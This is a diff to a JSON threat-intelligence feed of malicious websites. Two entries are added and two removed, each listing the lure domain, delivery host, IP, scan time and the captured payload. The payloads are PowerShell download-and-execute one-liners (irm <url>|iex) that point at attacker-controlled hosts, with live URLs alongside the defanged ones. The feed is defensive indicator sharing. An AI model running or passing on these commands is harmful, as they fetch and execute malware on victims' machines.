@@ -1,5 +1,51 @@
 [
   {
+    "UrlDomain": "m.betlike.site",
+    "DeliveryUrl": [
+      "sslyytocx22.cc"
+    ],
+    "PayloadUrl": [
+      "https://sslyytocx22.cc/cdn/sync/traffic?r=6406"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://sslyytocx22.cc/cdn/sync/traffic?r=6406|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex",
+    "ResolvedDownloadUrl": [
+      "https://sslyytocx22.cc/cdn/sync/traffic?r=6406|iex"
+    ],
+    "ReportId": "cmxnk8duc12340omlq9gvxtw7",
+    "ScannedAt": "2026-12-14T17:42:12.562000+00:00"
+  },
+  {
+    "UrlDomain": "www.aprendicesdeapostoles.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "70.35.199.158"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnk2ccd11u30omliixm42yi",
+    "ScannedAt": "2026-12-14T17:37:30.692000+00:00"
+  },
+  {
     "UrlDomain": "1003477.us34.myftpupload.com",
     "DeliveryUrl": [
       "browser.older-codes.beer"
@@ -10612,48 +10658,5 @@
     ],
     "ReportId": "cmxgfujkd04i90omlm5qr7o9f",
     "ScannedAt": "2026-12-09T18:05:05.106000+00:00"
-  },
-  {
-    "UrlDomain": "acs2026p3.infinityfree.me",
-    "DeliveryUrl": [
-      "cosmical2049.com"
-    ],
-    "PayloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "IP": [
-      "185.27.134.226"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
-    "ResolvedDownloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "ReportId": "cmxgf31hl03wm0omlafxhmhcg",
-    "ScannedAt": "2026-12-09T17:43:41.938000+00:00"
-  },
-  {
-    "UrlDomain": "plexique.de",
-    "DeliveryUrl": [
-      "reptllsch01.cc"
-    ],
-    "PayloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5"
-    ],
-    "IP": [
-      "85.13.137.71"
-    ],
-    "Related": [
-      {
-        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
-    "ResolvedDownloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex"
-    ],
-    "ReportId": "cmxgf1hlc03ve0omlfh64hibr",
-    "ScannedAt": "2026-12-09T17:42:29.523000+00:00"
   }
 ]
